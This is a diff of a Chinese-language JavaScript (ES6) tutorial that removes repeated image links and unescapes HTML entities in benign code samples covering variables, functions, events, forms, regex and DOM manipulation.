@@ -2,7 +2,6 @@
 title: "JavaScript(ES6)"
 ---
 
-![](/images/95f67f0f8154959b.jpeg)
 
 # JavaScript概述
 ## 什么是JavaScript？
@@ -164,7 +163,6 @@ JavaScript = ECMAScript(核心) + DOM(文档操作) + BOM(浏览器交互)
 
 
 
-![](/images/95f67f0f8154959b.jpeg)
 
 # HTML中引入JavaScript
 在HTML中引入JavaScript代码主要有以下几种方式：
@@ -173,7 +171,7 @@ JavaScript = ECMAScript(核心) + DOM(文档操作) + BOM(浏览器交互)
    直接在HTML元素的事件属性中写JS代码（已过时）：
 
 ```html
-&lt;button onclick="alert('按钮被点击')"&gt;点击&lt;/button&gt;
+<button onclick="alert('按钮被点击')">点击</button>
 ```
 
 + **缺点**：混合了结构与行为，难以维护。
@@ -192,9 +190,9 @@ JavaScript = ECMAScript(核心) + DOM(文档操作) + BOM(浏览器交互)
    直接在HTML文件中使用`<script>`标签包裹JavaScript代码：
 
 ```html
-&lt;script&gt;
+<script>
   console.log('内联JavaScript代码');
-&lt;/script&gt;
+</script>
 ```
 
 + **位置**：可以放在`<head>`或`<body>`中。
@@ -230,7 +228,7 @@ JavaScript = ECMAScript(核心) + DOM(文档操作) + BOM(浏览器交互)
    通过`<script>`标签的`src`属性引入外部JS文件：
 
 ```html
-&lt;script src="script.js"&gt;&lt;/script&gt;
+<script src="script.js"></script>
 ```
 
 + **位置**：通常放在`<body>`末尾（避免阻塞渲染），也可在`<head>`中配合`defer`或`async`使用。
@@ -255,8 +253,8 @@ document.body.appendChild(script);
 
 ### defer延迟执行
 ```html
-&lt;script src="script1.js" defer&gt;&lt;/script&gt;
-&lt;script src="script2.js" defer&gt;&lt;/script&gt;
+<script src="script1.js" defer></script>
+<script src="script2.js" defer></script>
 ```
 
 **defer 的执行时机：**
@@ -267,8 +265,8 @@ DOM 构建完成 → (开始执行 defer 脚本) → (所有 defer 脚本执行�
 
 ### async异步加载
 ```html
-&lt;script src="script1.js" async&gt;&lt;/script&gt;
-&lt;script src="script2.js" async&gt;&lt;/script&gt;
+<script src="script1.js" async></script>
+<script src="script2.js" async></script>
 ```
 
 + ✅ `**async**`** 脚本**：下载完js文件就执行，**不保证DOM是否就绪**，适合独立任务。
@@ -306,7 +304,6 @@ add(10, 20);
 
 
 
-![](/images/95f67f0f8154959b.jpeg)
 
 # JavaScript标识符
 `JavaScript`的学习可以参考官方文档：[**MDN Web Docs**](https://developer.mozilla.org/zh-CN/)
@@ -372,7 +369,6 @@ let canEdit = true;
 ```
 
 # JavaScript关键字
-![](/images/95f67f0f8154959b.jpeg)
 
 **关键字** 是 JavaScript 语言中具有特殊含义的保留字，它们用于控制程序结构（如 `if`, `for`）、定义变量（如 `let`, `const`）、声明函数（如 `function`）等。
 
@@ -458,7 +454,6 @@ let canEdit = true;
 `enum``implements``interface``package``private``protected``public``static`
 
 # JavaScript字面量
-![](/images/95f67f0f8154959b.jpeg)
 
 **字面量（Literals）** 是直接在代码中表示固定值的语法形式，它们不需要计算或解析，直接代表其字面意义。**JS中都有哪些类型的字面量呢？**
 
@@ -601,7 +596,6 @@ const sym = Symbol("description");
 后面课程详细讲。
 
 # JavaScript变量
-![](/images/95f67f0f8154959b.jpeg)
 
 ## 什么是变量
 **变量**是编程中用于存储数据的命名容器。可以将变量想象成一个贴有标签的盒子：
@@ -651,7 +645,7 @@ name = "张三"; // 后续赋值
 函数作用域可以这样理解：
 
 ```html
-&lt;script&gt;
+<script>
   function test(){
     if(true){
       var a = 10;
@@ -660,19 +654,19 @@ name = "张三"; // 后续赋值
     console.log(a);
   }
   test();
-&lt;/script&gt;
+</script>
 ```
 
 全局的 var 变量会挂载到 window 对象上，可以测试一下：
 
 ```html
-&lt;script&gt;
+<script>
     var a = 100;
     console.log(window.a); // 100
 
     let b = 200;
     console.log(window.b); // undefined
-&lt;/script&gt;
+</script>
 ```
 
 ### let
@@ -691,7 +685,7 @@ count = 1;     // 可以重新赋值
 块级作用域可以这样理解：
 
 ```html
-&lt;script&gt;
+<script>
   function test(){
     if(true){
       let a = 10;
@@ -700,7 +694,7 @@ count = 1;     // 可以重新赋值
     console.log(a);
   }
   test();
-&lt;/script&gt;
+</script>
 ```
 
 ### const
@@ -863,18 +857,18 @@ console.log(value); // 输出"全局"
 在 JavaScript 中，如果在函数体内定义变量时没有使用 `var`、`let` 或 `const` 关键字，那么这个变量会被隐式创建为 **全局变量**，即使它是在函数内部定义的。
 
 ```html
-&lt;script&gt;
+<script>
   function greet(){
     // 隐式全局变量
     username = "jackson";
   }
-&lt;/script&gt;
+</script>
 ```
 
 在 **严格模式（**`**'use strict'**`**）** 下，直接给未声明的变量赋值会抛出 `ReferenceError`
 
 ```html
-&lt;script&gt;
+<script>
   // 使用严格模式
   'use strict'
   
@@ -884,13 +878,12 @@ console.log(value); // 输出"全局"
   }
 
   greet();
-&lt;/script&gt;
+</script>
 ```
 
 JavaScript 在非严格模式下允许隐式创建全局变量，这是语言早期设计的一个缺陷。严格模式和现代声明关键字（`let`/`const`）的引入，正是为了纠正这种行为，使代码更可预测和可维护。
 
 # JavaScript 程序调试
-![](/images/95f67f0f8154959b.jpeg)
 
 以下所讲内容是基于 Chrome 浏览器的。
 
@@ -899,18 +892,18 @@ JavaScript 在非严格模式下允许隐式创建全局变量，这是语言早
 
 ```html
 &lt;!DOCTYPE html>
-&lt;html lang="en"&gt;
-&lt;head&gt;
-  &lt;meta charset="UTF-8"&gt;
-  &lt;meta name="viewport" content="width=device-width, initial-scale=1.0"&gt;
-  &lt;title&gt;Console上执行临时的JS代码&lt;/title&gt;
-&lt;/head&gt;
-&lt;body&gt;
-  &lt;script&gt;
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Console上执行临时的JS代码</title>
+</head>
+<body>
+  <script>
     let username = 'jackson';
-  &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+  </script>
+</body>
+</html>
 ```
 
 F12 打开调试面板，点击 `Console`控制台面板，直接在控制台上输入 JS 代码可以临时执行一段 JS 代码，如下：
@@ -926,20 +919,20 @@ F12 打开调试面板，点击 `Console`控制台面板，直接在控制台上
 
 ```html
 &lt;!DOCTYPE html>
-&lt;html lang="en"&gt;
-&lt;head&gt;
-  &lt;meta charset="UTF-8"&gt;
-  &lt;meta name="viewport" content="width=device-width, initial-scale=1.0"&gt;
-  &lt;title&gt;Sources面板上添加断点调试JS&lt;/title&gt;
-&lt;/head&gt;
-&lt;body&gt;
-  &lt;script&gt;
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Sources面板上添加断点调试JS</title>
+</head>
+<body>
+  <script>
     let username = 'jackson';
     username = username.substring(4);
     console.log(`username=${username}`);
-  &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+  </script>
+</body>
+</html>
 ```
 
 添加断点调试，如下：
@@ -952,7 +945,6 @@ F12 打开调试面板，点击 `Console`控制台面板，直接在控制台上
 ![](/images/7f892f96a12336f8.png)
 
 # JavaScript中的函数
-![](/images/95f67f0f8154959b.jpeg)
 
 ## 什么是函数
 函数是 JavaScript 中的基本构建块之一，它是一段可重复使用的代码块，可以接受输入（参数），执行特定任务，并返回结果。
@@ -1254,7 +1246,7 @@ logger('用户正在登录');
 
 function sum(...numbers) {
   let result = 0;
-  for(let i = 0; i &lt; numbers.length; i++){
+  for(let i = 0; i < numbers.length; i++){
     result += numbers[i];
   }
   return result;
@@ -1351,7 +1343,6 @@ obj.sayName(); // 输出: "Alice"
 ```
 
 # JavaScript数据类型
-![](/images/95f67f0f8154959b.jpeg)
 
 在 JavaScript 中，数据类型可以分为 **基本数据类型（Primitive Types）** 和 **引用数据类型（Reference Types）** 两大类：
 
@@ -1533,7 +1524,6 @@ console.log(Object.prototype.toString.call({})); // '[object Object]'
 ```
 
 # ES6的模块化
-![](/images/95f67f0f8154959b.jpeg)
 
 ## 模块化是什么
 **模块化** 就是把代码拆分成多个独立的文件（模块），每个模块负责一个特定的功能，然后通过导入（`import`）和导出（`export`）来组合使用。这样可以：
@@ -1565,8 +1555,8 @@ console.log(PI);         // 输出: 3.14
 
 ### 在 HTML 中加载模块
 ```html
-&lt;script type="module" src="main.js"&gt;&lt;/script&gt;
-&lt;!-- 必须加上 type="module" --&gt;
+<script type="module" src="main.js"></script>
+<!-- 必须加上 type="module" -->
 ```
 
 ### VS Code安装Live Server插件
@@ -1676,7 +1666,6 @@ import './some-module.js';
 3. `type="module"`：告诉浏览器这是一个模块化脚本，支持 `import/export`。
 
 # JavaScript运算符
-![](/images/95f67f0f8154959b.jpeg)
 
 JavaScript 运算符可以分为以下几大类：
 
@@ -1978,7 +1967,6 @@ console.log(name);
 + `async/await` 等待Promise
 
 # JavaScript控制语句
-![](/images/95f67f0f8154959b.jpeg)
 
 JavaScript 中的控制语句可以分为以下几类：
 
@@ -2148,7 +2136,7 @@ const myObject = {
     return {
       // 必须使用箭头函数，因为只有这样才能保证this指向myObject。
       next: () => {
-        if (index &lt; this.data.length) {
+        if (index < this.data.length) {
           // 迭代器协议中规定，next()方法的对象需要包含两个属性：value，done。
           return { value: this.data[index++], done: false };
         } else {
@@ -2177,7 +2165,7 @@ let user = {
 
     return {
       next: () => {
-        if (index &lt; keys.length) {
+        if (index < keys.length) {
           let key = keys[index++];
           return { value: `${key}: ${this[key]}`, done: false };
         }
@@ -2291,7 +2279,6 @@ for (let value of user) {
 + `return` 语句 (在函数中)
 
 # JavaScript 异常处理
-![](/images/95f67f0f8154959b.jpeg)
 
 异常处理是 JavaScript 编程中的重要概念，它能帮助我们优雅地处理程序运行中可能出现的错误情况。本文将从基础语法角度，详细介绍 JavaScript 中的异常处理机制。
 
@@ -2359,10 +2346,10 @@ try {
 
 ```javascript
 function checkAge(age) {
-  if (age &lt; 0) {
+  if (age < 0) {
     throw new Error('年龄不能为负数');
   }
-  if (age &lt; 18) {
+  if (age < 18) {
     throw new Error('未满18岁');
   }
   return '验证通过';
@@ -2413,7 +2400,7 @@ function validateInput(input) {
   if (!input) {
     throw new MyCustomError('输入不能为空', { code: 'EMPTY_INPUT' });
   }
-  if (input.length &lt; 5) {
+  if (input.length < 5) {
     throw new MyCustomError('输入太短', { code: 'TOO_SHORT', minLength: 5 });
   }
 }
@@ -2431,7 +2418,6 @@ try {
 ```
 
 # JavaScript常用全局函数
-![](/images/95f67f0f8154959b.jpeg)
 
 以下是 JavaScript 中可以直接调用的**全局函数**（不依赖任何对象，属于全局作用域），包括 **ECMAScript 标准函数** 和 **浏览器环境提供的函数**，并附带简单示例：
 
@@ -2497,7 +2483,6 @@ JavaScript中所有URI编码/解码函数都固定采用UTF-8字符集
 
 
 # JavaScript常用内置对象
-![](/images/95f67f0f8154959b.jpeg)
 
 ## Object 的常用方法
 + `Object.keys(obj)` - 返回对象可枚举属性
@@ -2862,7 +2847,6 @@ console.log("场景3:", double(7)); // 14
 ```
 
 # JavaScript事件
-![](/images/95f67f0f8154959b.jpeg)
 
 ## 事件列表
 以下是 JavaScript 中常用的各类事件分类列表：
@@ -2931,34 +2915,34 @@ console.log("场景3:", double(7)); // 14
 
 ### HTML 内联事件属性
 ```html
-&lt;button onclick="handleClick()"&gt;点击我&lt;/button&gt;
-&lt;script&gt;
+<button onclick="handleClick()">点击我</button>
+<script>
   function handleClick() {
     console.log('按钮被点击了');
   }
-&lt;/script&gt;
+</script>
 ```
 
 ### DOM 属性事件处理器
 ```html
-&lt;button id='myButton'&gt;点击我&lt;/button&gt;
-&lt;script&gt;
+<button id='myButton'>点击我</button>
+<script>
   const btn = document.getElementById('myButton');
   btn.onclick = function() {
     console.log('按钮被点击了');
   };
-&lt;/script&gt;
+</script>
 ```
 
 ### addEventListener()方法
 ```html
-&lt;button id='myButton'&gt;点击我&lt;/button&gt;
-&lt;script&gt;
+<button id='myButton'>点击我</button>
+<script>
     const btn = document.getElementById('myButton');
     btn.addEventListener('click', function(){
         console.log('按钮被点击了');
     });
-&lt;/script&gt;
+</script>
 ```
 
 ## DOM 元素加载完毕
@@ -2969,36 +2953,36 @@ console.log("场景3:", double(7)); // 14
 
 ### window.onload
 ```html
-&lt;button id='myButton'&gt;点击我&lt;/button&gt;
-&lt;script&gt;
+<button id='myButton'>点击我</button>
+<script>
     window.onload = function(){
         const btn = document.getElementById('myButton');
         btn.addEventListener('click', function(){
             console.log('按钮被点击了');
         });
     }
-&lt;/script&gt;
+</script>
 ```
 
 ### DOMContentLoaded
 ```html
-&lt;button id='myButton'&gt;点击我&lt;/button&gt;
-&lt;script&gt;
+<button id='myButton'>点击我</button>
+<script>
     document.addEventListener('DOMContentLoaded', function(){
         const btn = document.getElementById('myButton');
         btn.addEventListener('click', function(){
             console.log('按钮被点击了!!');
         });
     });
-&lt;/script&gt;
+</script>
 ```
 
 ## 回调函数的 event 参数
 为 DOM 元素绑定事件时一般都会有一个回调函数，当回调函数被调用时会自动传递过来一个 event 对象，这个 event 对象代表了刚发生的这个事件。`event.target`属性可以获取到发生事件的 DOM 元素。
 
 ```html
-&lt;button id='myButton'&gt;点击我&lt;/button&gt;
-&lt;script&gt;
+<button id='myButton'>点击我</button>
+<script>
     document.addEventListener('DOMContentLoaded', function(){
         const btn = document.getElementById('myButton');
         // 注意：在非严格模式下，可以直接使用 event，浏览器会自动将其作为全局变量。(建议函数的参数写上event，这样在严格模式下不会报错。)
@@ -3006,7 +2990,7 @@ console.log("场景3:", double(7)); // 14
             console.log(`${event.target.innerText}：按钮被点击了!!`);
         });
     });
-&lt;/script&gt;
+</script>
 ```
 
 ## 事件冒泡机制
@@ -3027,7 +3011,7 @@ console.log("场景3:", double(7)); // 14
     点击我
   
 
-&lt;script&gt;
+<script>
   // 末尾添加true参数就表示该事件是捕获阶段。
   document.getElementById("grandparent").addEventListener(
     "click",
@@ -3065,7 +3049,7 @@ console.log("场景3:", double(7)); // 14
   document.getElementById("child").addEventListener("click", function () {
     console.log("冒泡阶段：Child clicked");
   });
-&lt;/script&gt;
+</script>
 ```
 
 点击"点击我"时，控制台会输出:
@@ -3086,36 +3070,36 @@ document.getElementById('parent').addEventListener('click', function(event) {
 利用冒泡机制可以实现事件委托(Event Delegation)，将事件处理程序绑定到父元素而非每个子元素（**绑定到父元素上，就等于是给它的子孙都绑定了该事件**）:
 
 ```html
-&lt;ul id="myList"&gt;
-  &lt;li&gt;项目1&lt;/li&gt;
-  &lt;li&gt;项目2&lt;/li&gt;
-  &lt;li&gt;项目3&lt;/li&gt;
-&lt;/ul&gt;
-&lt;script&gt;
+<ul id="myList">
+  <li>项目1</li>
+  <li>项目2</li>
+  <li>项目3</li>
+</ul>
+<script>
   document.getElementById('myList').addEventListener('click', function(event) {
     if(event.target.tagName === 'LI') {
       console.log('点击了:', event.target.textContent);
     }
   });
-&lt;/script&gt;
+</script>
 ```
 
 以上代码也可以这样写：
 
 ```html
-    &lt;ul id="myList"&gt;
-        &lt;li class="myItem"&gt;项目1&lt;/li&gt;
-        &lt;li class="myItem"&gt;项目2&lt;/li&gt;
-        &lt;li class="myItem"&gt;项目3&lt;/li&gt;
-    &lt;/ul&gt;
+    <ul id="myList">
+        <li class="myItem">项目1</li>
+        <li class="myItem">项目2</li>
+        <li class="myItem">项目3</li>
+    </ul>
 
-    &lt;script&gt;
+    <script>
         document.getElementById('myList').addEventListener('click', function(event) {
             if(event.target.matches('.myItem')) {
                 console.log('点击了:', event.target.textContent);
             }
         });
-    &lt;/script&gt;
+    </script>
 ```
 
 **matches 方法：原生 DOM 方法，用于检查元素是否匹配指定的 CSS 选择器**
@@ -3130,10 +3114,10 @@ document.getElementById('parent').addEventListener('click', function(event) {
 1. 对于 addEventListener() 添加的监听器
 
 ```html
-&lt;button id="btn"&gt;click me&lt;/button&gt;
-&lt;button id="removeBtn"&gt;remove click&lt;/button&gt;
+<button id="btn">click me</button>
+<button id="removeBtn">remove click</button>
 
-&lt;script&gt;
+<script>
   document.addEventListener('DOMContentLoaded', function(){
     const btn = document.getElementById('btn');
     const handler = function(){
@@ -3145,16 +3129,16 @@ document.getElementById('parent').addEventListener('click', function(event) {
       btn.removeEventListener('click', handler);
     });
   });
-&lt;/script&gt;
+</script>
 ```
 
 2. 对于 DOM 属性方式
 
 ```html
-&lt;button id="btn"&gt;click me&lt;/button&gt;
-&lt;button id="removeBtn"&gt;remove click&lt;/button&gt;
+<button id="btn">click me</button>
+<button id="removeBtn">remove click</button>
 
-&lt;script&gt;
+<script>
   document.addEventListener('DOMContentLoaded', function(){
     const btn = document.getElementById('btn');
     const handler = function(){
@@ -3166,7 +3150,7 @@ document.getElementById('parent').addEventListener('click', function(event) {
       btn.onclick = null;
     });
   });
-&lt;/script&gt;
+</script>
 ```
 
 ## 阻止事件默认行为
@@ -3175,62 +3159,62 @@ document.getElementById('parent').addEventListener('click', function(event) {
 
 ```html
 [百度](https://www.baidu.com)
-&lt;script&gt;
+<script>
   const goBaiDu = document.getElementById('goBaiDu');
   goBaiDu.addEventListener('click', function(event){
     console.log(`${event.target.textContent}被点击了`);
     // 事件可以正常发生，但只要执行以下代码，浏览器的默认行为就会被阻止
     event.preventDefault();
   });
-&lt;/script&gt;
+</script>
 ```
 
 ### 点击表单提交按钮时的默认行为
 当点击表单的提交按钮时，首先会触发表单的 submit 事件，当事件发生之后，浏览器会有默认行为：向 web 服务器提交表单数据并发送请求。如果你想阻止浏览器的这个默认行为可以调用：`event.preventDefault();`
 
 ```html
-&lt;form action="http://localhost:80/login" method="get" id="userForm"&gt;
-    用户名：&lt;input type="text" name="username" required&gt;
+<form action="http://localhost:80/login" method="get" id="userForm">
+    用户名：<input type="text" name="username" required>
 
-    密码：&lt;input type="password" name="password" required&gt;
+    密码：<input type="password" name="password" required>
 
-    &lt;button&gt;登录&lt;/button&gt;
-&lt;/form&gt;
+    <button>登录</button>
+</form>
 
-&lt;script&gt;
+<script>
     const userForm = document.getElementById('userForm');
     userForm.addEventListener('submit', function(event){
         console.log('表单提交事件发生了');
         event.preventDefault();
     });
-&lt;/script&gt;
+</script>
 ```
 
 ### 点击复选框时的默认行为
 用户点击复选框时发生 click 事件，浏览器的默认行为是：当复选框上发生 click 事件时，复选框将显示对钩。当然，你也可以阻止这个默认行为。
 
 ```html
-&lt;input type="checkbox"&gt;
+<input type="checkbox">
 
-&lt;script&gt;
+<script>
     const checkElt = document.querySelector('input');
     checkElt.addEventListener('click', function(event){
         console.log('复选框的click事件发生！');
         event.preventDefault();
     });
-&lt;/script&gt;
+</script>
 ```
 
 ### 网页上点击右键时的默认行为
 用户在网页上点击鼠标右键的时候会弹出一个菜单，这也是一种默认行为，想要阻止弹出菜单也是可以的。
 
 ```html
-&lt;script&gt;
+<script>
     document.addEventListener('contextmenu', function(event){
         console.log('用户在网页上点击了鼠标右键');
         event.preventDefault();
     });
-&lt;/script&gt;
+</script>
 ```
 
 ### 默认行为总结
@@ -3252,25 +3236,25 @@ document.getElementById('parent').addEventListener('click', function(event) {
 ### 手动调用事件方法
 ```html
 &lt;!DOCTYPE html>
-&lt;html lang="en"&gt;
-  &lt;head&gt;
-    &lt;meta charset="UTF-8" /&gt;
-    &lt;meta name="viewport" content="width=device-width, initial-scale=1.0" /&gt;
-    &lt;title&gt;Document&lt;/title&gt;
-  &lt;/head&gt;
-  &lt;body&gt;
-    &lt;form action="http://localhost:8080/user/save"&gt;
-      用户名：&lt;input type="text" name="username" value="jackson" /&gt;
-      &lt;button id="submitBtn"&gt;提交&lt;/button&gt;
-    &lt;/form&gt;
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Document</title>
+  </head>
+  <body>
+    <form action="http://localhost:8080/user/save">
+      用户名：<input type="text" name="username" value="jackson" />
+      <button id="submitBtn">提交</button>
+    </form>
 
-    &lt;script&gt;
+    <script>
       setTimeout(function () {
         document.querySelector("#submitBtn").click();
       }, 3000);
-    &lt;/script&gt;
-  &lt;/body&gt;
-&lt;/html&gt;
+    </script>
+  </body>
+</html>
 
 ```
 
@@ -3284,19 +3268,19 @@ document.getElementById('parent').addEventListener('click', function(event) {
 #### 派发事件
 ```javascript
 &lt;!DOCTYPE html>
-&lt;html lang="en"&gt;
-  &lt;head&gt;
-    &lt;meta charset="UTF-8" /&gt;
-    &lt;meta name="viewport" content="width=device-width, initial-scale=1.0" /&gt;
-    &lt;title&gt;Document&lt;/title&gt;
-  &lt;/head&gt;
-  &lt;body&gt;
-    &lt;form action="http://localhost:8080/user/save"&gt;
-      用户名：&lt;input type="text" name="username" value="jackson" /&gt;
-      &lt;button id="submitBtn"&gt;提交&lt;/button&gt;
-    &lt;/form&gt;
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Document</title>
+  </head>
+  <body>
+    <form action="http://localhost:8080/user/save">
+      用户名：<input type="text" name="username" value="jackson" />
+      <button id="submitBtn">提交</button>
+    </form>
 
-    &lt;script&gt;
+    <script>
 
       // 绑定事件
       document.querySelector("#submitBtn").addEventListener("click", function(){
@@ -3312,16 +3296,16 @@ document.getElementById('parent').addEventListener('click', function(event) {
         // 派发事件
         document.querySelector("#submitBtn").dispatchEvent(clickEvent);
       }, 3000);
-    &lt;/script&gt;
-  &lt;/body&gt;
-&lt;/html&gt;
+    </script>
+  </body>
+</html>
 
 ```
 
 #### 派发自定义事件
 ```html
-&lt;button id="btn"&gt;click me&lt;/button&gt;
-&lt;script&gt;
+<button id="btn">click me</button>
+<script>
   const btn = document.getElementById("btn");
   btn.addEventListener("myEvent", function (event) {
     console.log(event.detail.message);
@@ -3337,7 +3321,7 @@ document.getElementById('parent').addEventListener('click', function(event) {
   });
   // 派发事件
   btn.dispatchEvent(myEvent);
-&lt;/script&gt;
+</script>
 ```
 
 注意：
@@ -3350,10 +3334,10 @@ document.getElementById('parent').addEventListener('click', function(event) {
 `form.submit()`：只提交表单，不触发表单的 submit 事件。
 
 ```html
-&lt;form action="http://localhost:80/save" method="get"&gt;
-    用户名：&lt;input type="text" name="username" value="jack"&gt;
-&lt;/form&gt;
-&lt;script&gt;
+<form action="http://localhost:80/save" method="get">
+    用户名：<input type="text" name="username" value="jack">
+</form>
+<script>
     // 给form表单绑定submit事件
     const userForm = document.querySelector('form');
     userForm.addEventListener('submit', function(){
@@ -3361,7 +3345,7 @@ document.getElementById('parent').addEventListener('click', function(event) {
     });
     // 调用方法提交表单，测试form表单的submit事件是否发生
     userForm.submit();
-&lt;/script&gt;
+</script>
 ```
 
 
@@ -3369,10 +3353,10 @@ document.getElementById('parent').addEventListener('click', function(event) {
 `dispatchEvent(new Event('submit'))`：只触发 submit 事件，不会提交表单。
 
 ```html
-&lt;form action="http://localhost:80/save" method="get"&gt;
-    用户名：&lt;input type="text" name="username" value="jack"&gt;
-&lt;/form&gt;
-&lt;script&gt;
+<form action="http://localhost:80/save" method="get">
+    用户名：<input type="text" name="username" value="jack">
+</form>
+<script>
     // 给form表单绑定submit事件
     const userForm = document.querySelector('form');
     userForm.addEventListener('submit', function(){
@@ -3384,7 +3368,7 @@ document.getElementById('parent').addEventListener('click', function(event) {
     });
     // 让submit事件发生，但是要看一下表单是否会提交
     userForm.dispatchEvent(new Event('submit'));
-&lt;/script&gt;
+</script>
 ```
 
 
@@ -3392,10 +3376,10 @@ document.getElementById('parent').addEventListener('click', function(event) {
 `form.requestSubmit()`：既触发表单的 submit 事件，又提交表单。
 
 ```html
-&lt;form action="http://localhost:80/save" method="get"&gt;
-    用户名：&lt;input type="text" name="username" value="jack"&gt;
-&lt;/form&gt;
-&lt;script&gt;
+<form action="http://localhost:80/save" method="get">
+    用户名：<input type="text" name="username" value="jack">
+</form>
+<script>
     // 给form表单绑定submit事件
     const userForm = document.querySelector('form');
     userForm.addEventListener('submit', function(){
@@ -3403,11 +3387,10 @@ document.getElementById('parent').addEventListener('click', function(event) {
     });
     // 触发submit事件，并且提交表单
     userForm.requestSubmit();
-&lt;/script&gt;
+</script>
 ```
 
 # JavaScript使用正则表达式
-![](/images/95f67f0f8154959b.jpeg)
 
 ## 正则表达式概述
 正则表达式（Regular Expression，简称 regex 或 regexp）是一种用于描述字符串模式的特殊语法。它由一系列字符和特殊符号构成，用于定义搜索模式，主要用于字符串的匹配、查找、替换和分割等操作。正则表达式提供了一种灵活、高效的方式来处理文本数据。
@@ -3598,14 +3581,14 @@ str.match(/^a\d/gm);  // ["a1", "a2", "a3"]
 **第一种方案**：使用正则表达式对象的 exec 方法
 
 ```html
-&lt;script&gt;
+<script>
     const str = '123x456y789';
     const regExp = /\d+/g; // g标志非常重要。
     let match;
     while((match = regExp.exec(str)) !== null){
         console.log(match[0]);
     }
-&lt;/script&gt;
+</script>
 ```
 
 
@@ -3613,11 +3596,11 @@ str.match(/^a\d/gm);  // ["a1", "a2", "a3"]
 **第二种方案**：使用字符串对象的 match 方法
 
 ```html
-&lt;script&gt;
+<script>
     const str = '123x456y789';
     const regExp = /\d+/g; // g标志非常重要
     console.log(str.match(regExp));
-&lt;/script&gt;
+</script>
 ```
 
 ### 实现邮箱地址验证
@@ -3625,12 +3608,12 @@ str.match(/^a\d/gm);  // ["a1", "a2", "a3"]
 
 ```html
 &lt;!DOCTYPE html>
-&lt;html lang="zh-CN"&gt;
-&lt;head&gt;
-    &lt;meta charset="UTF-8"&gt;
-    &lt;meta name="viewport" content="width=device-width, initial-scale=1.0"&gt;
-    &lt;title&gt;邮箱地址验证演示&lt;/title&gt;
-    &lt;style&gt;
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>邮箱地址验证演示</title>
+    <style>
         body {
             font-family: 'Arial', sans-serif;
             background: linear-gradient(135deg, #f5f7fa 0%, #c3cfe2 100%);
@@ -3715,22 +3698,22 @@ str.match(/^a\d/gm);  // ["a1", "a2", "a3"]
             border: 1px solid #f5c6cb;
             display: block;
         }
-    &lt;/style&gt;
-&lt;/head&gt;
-&lt;body&gt;
+    </style>
+</head>
+<body>
     
-        &lt;h1&gt;邮箱地址验证演示&lt;/h1&gt;
+        <h1>邮箱地址验证演示</h1>
         
         
-            &lt;input type="email" id="emailInput" placeholder="请输入邮箱地址" autocomplete="off"&gt;
+            <input type="email" id="emailInput" placeholder="请输入邮箱地址" autocomplete="off">
         
         
-        &lt;button id="validateBtn"&gt;验证邮箱地址&lt;/button&gt;
+        <button id="validateBtn">验证邮箱地址</button>
         
         
     
 
-    &lt;script&gt;
+    <script>
         document.getElementById('validateBtn').addEventListener('click', function() {
             const email = document.getElementById('emailInput').value.trim();
             const messageElement = document.getElementById('message');
@@ -3752,15 +3735,14 @@ str.match(/^a\d/gm);  // ["a1", "a2", "a3"]
                 messageElement.className = "message invalid";
             }
         });
-    &lt;/script&gt;
-&lt;/body&gt;
-&lt;/html&gt;
+    </script>
+</body>
+</html>
 ```
 
 # DOM 编程
 
 
-![](/images/95f67f0f8154959b.jpeg)
 
 DOM编程是指使用JavaScript来操作**文档对象模型(Document Object Model)**，从而动态地改变网页内容、结构和样式的编程方式。
 
@@ -3772,7 +3754,7 @@ header.textContent = '欢迎学习DOM编程!';
 
 // 示例2：通过类名获取元素集合
 let items = document.getElementsByClassName('item');
-for (let i = 0; i &lt; items.length; i++) {
+for (let i = 0; i < items.length; i++) {
     items[i].style.color = 'blue';
 }
 
@@ -3831,7 +3813,7 @@ container.lastElementChild // div
 ```javascript
 // 创建文档片段对象
 const fragment = document.createDocumentFragment();
-for(let i = 0; i &lt; 10; i++){
+for(let i = 0; i < 10; i++){
   const li = document.createElement("li");
   li.textContent = `项目${i}`;
   // 把节点先追加到文档片段对象中。
@@ -3889,30 +3871,30 @@ textInput.addEventListener('input', function() {
 
 ```html
 &lt;!DOCTYPE html>
-&lt;html lang="zh-CN"&gt;
-  &lt;head&gt;
-    &lt;meta charset="UTF-8"&gt;
-    &lt;meta name="viewport" content="width=device-width, initial-scale=1.0"&gt;
-    &lt;title&gt;DOM元素遍历与父元素查找示例&lt;/title&gt;
-  &lt;/head&gt;
-  &lt;body&gt;
-    &lt;!-- 示例1：遍历子元素 --&gt;
-    &lt;h2&gt;遍历子元素示例&lt;/h2&gt;
-    &lt;ul id="my-list"&gt;
-      &lt;li&gt;项目 1&lt;/li&gt;
-      &lt;li&gt;项目 2&lt;/li&gt;
-      &lt;li&gt;项目 3&lt;/li&gt;
-      &lt;li&gt;项目 4&lt;/li&gt;
-    &lt;/ul&gt;
+<html lang="zh-CN">
+  <head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DOM元素遍历与父元素查找示例</title>
+  </head>
+  <body>
+    <!-- 示例1：遍历子元素 -->
+    <h2>遍历子元素示例</h2>
+    <ul id="my-list">
+      <li>项目 1</li>
+      <li>项目 2</li>
+      <li>项目 3</li>
+      <li>项目 4</li>
+    </ul>
 
-    &lt;!-- 示例2：查找父元素 --&gt;
-    &lt;h2&gt;查找父元素示例&lt;/h2&gt;
+    <!-- 示例2：查找父元素 -->
+    <h2>查找父元素示例</h2>
     
       这是一个父元素
       这是一个子元素，点击我会高亮父元素
     
 
-    &lt;script&gt;
+    <script>
       // 示例1：遍历子元素
       let list = document.getElementById('my-list');
       let items = list.children;
@@ -3936,9 +3918,9 @@ textInput.addEventListener('input', function() {
 
         console.log("父元素ID:", parent.id);
       });
-    &lt;/script&gt;
-  &lt;/body&gt;
-&lt;/html&gt;
+    </script>
+  </body>
+</html>
 ```
 
 ## 属性操作
@@ -3950,16 +3932,16 @@ textInput.addEventListener('input', function() {
 
 ```html
 &lt;!DOCTYPE html>
